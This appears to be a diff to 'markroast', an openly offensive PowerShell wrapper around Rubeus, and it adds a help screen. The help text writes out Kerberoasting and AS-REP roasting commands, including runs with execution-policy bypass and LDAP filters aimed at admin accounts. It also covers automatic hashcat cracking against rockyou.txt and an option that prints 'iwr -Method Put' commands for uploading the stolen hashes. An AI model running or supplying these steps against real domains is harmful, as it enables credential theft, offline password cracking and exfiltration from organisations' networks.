@@ -28,6 +28,8 @@ param(
     [switch]$Wizard,
     [switch]$Auto,
     [switch]$Man,
+    [Alias("h")]
+    [switch]$Help,
     [switch]$Exam,
     [switch]$NoColor,
     [string]$Json,
@@ -35,6 +37,45 @@ param(
     [string]$Wordlist,
     [string]$UploadUrl
 )
+
+if ($Help) {
+    Write-Host "markroast -- Kerberoasting + AS-REP roasting wizard (Rubeus engine)"
+    Write-Host ""
+    Write-Host "USAGE"
+    Write-Host "  powershell -ep bypass -f markroast.ps1 -Wizard"
+    Write-Host "  powershell -ep bypass -f markroast.ps1 -Scope <stats|all|admin|user|asrep> [-User <name>]"
+    Write-Host "  powershell -ep bypass -f markroast.ps1 -Auto -Scope all -Wordlist rockyou.txt"
+    Write-Host "  powershell -ep bypass -f markroast.ps1 -Man"
+    Write-Host ""
+    Write-Host "SCOPES"
+    Write-Host "  stats  kerberoast /stats           free recon, no tickets requested"
+    Write-Host "  all    kerberoast /nowrap           request+crack every Kerberoastable account"
+    Write-Host "  admin  kerberoast /ldapfilter:admincount=1 /nowrap   high-value accounts only"
+    Write-Host "  user   kerberoast /user:<name> /nowrap               single named account"
+    Write-Host "  asrep  asreproast /format:hashcat /nowrap   no valid creds needed at all"
+    Write-Host ""
+    Write-Host "OPTIONS"
+    # Unary comma (,@(...)) on each row is required -- without it PowerShell
+    # flattens the array-of-pairs into one flat list of strings when @()
+    # collects statement output, silently turning $o[0]/$o[1] into character
+    # indexing on a single string instead of the intended two-element pair.
+    $opts = @(
+        ,@("-Wizard",            "Interactive menu for scope selection")
+        ,@("-Auto",              "Force non-interactive (implied when stdin isn't a terminal)")
+        ,@("-Man",                "Print the manual command sequence only; run nothing")
+        ,@("-Help, -h",           "This screen")
+        ,@("-User <name>",        "Required for -Scope user; optional filter for -Scope asrep")
+        ,@("-RubeusPath <path>",  "Path to Rubeus.exe (auto-discovered under C:\Tools if omitted)")
+        ,@("-Json <path>",        "Write results as { Accounts, ModeFiles, UploadUrl } JSON")
+        ,@("-HashFile <base>",    "Base name for exported hash files (default markroast_hashes)")
+        ,@("-Wordlist <path>",    "If hashcat is on PATH, auto-crack and show cracked passwords")
+        ,@("-UploadUrl <url>",    "Print ready-to-paste iwr -Method Put transfer commands")
+        ,@("-Exam",                "Trim low-signal output (hides PwdLastSet)")
+        ,@("-NoColor",             "Disable ANSI colour")
+    )
+    foreach ($o in $opts) { Write-Host ("  {0,-22}{1}" -f $o[0], $o[1]) }
+    exit 0
+}
 
 $ErrorActionPreference = "SilentlyContinue"
 $ProgressPreference    = "SilentlyContinue"
